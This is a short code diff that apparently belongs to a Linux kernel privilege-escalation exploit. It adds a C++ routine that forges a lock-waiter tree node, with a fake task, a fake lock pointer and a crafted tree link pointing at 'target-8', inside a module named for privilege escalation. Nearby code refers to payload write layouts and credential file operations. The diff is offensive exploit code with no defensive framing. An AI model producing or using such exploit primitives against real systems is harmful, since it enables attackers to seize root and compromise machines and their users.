@@ -53,6 +53,26 @@ namespace lsprivilege::memory {
                span_store64(buffer, waiter_offset + lock_offset, fake_lock);
     }
 
+    bool encode_multicast_erase_node(std::span<std::byte> buffer,
+                                     size_t waiter_offset, size_t task_offset,
+                                     size_t lock_offset, uintptr_t node_parent_color,
+                                     uintptr_t node_child, uintptr_t fake_task,
+                                     uintptr_t fake_lock) noexcept {
+        /* Matches the proven multicast erase-node layout: tree_entry is
+         * {target-8, child, 0}, pi_tree_entry is zeroed, task/lock at the
+         * profile offsets, wake_state/prio/deadline overwritten with 0/140. */
+        return span_store64(buffer, waiter_offset + 0x00, node_parent_color) &&
+               span_store64(buffer, waiter_offset + 0x08, node_child) &&
+               span_store64(buffer, waiter_offset + 0x10, 0) &&
+               span_store64(buffer, waiter_offset + 0x18, 0) &&
+               span_store64(buffer, waiter_offset + 0x20, 0) &&
+               span_store64(buffer, waiter_offset + 0x28, 0) &&
+               span_store64(buffer, waiter_offset + task_offset, fake_task) &&
+               span_store64(buffer, waiter_offset + lock_offset, fake_lock) &&
+               span_store64(buffer, waiter_offset + 0x40, 0) &&
+               span_store64(buffer, waiter_offset + 0x44, 140);
+    }
+
     PayloadWriteLayout payload_write_layout(
         const WriteRequest *request, uintptr_t page_base,
         uintptr_t default_fops, uintptr_t credential_fops,
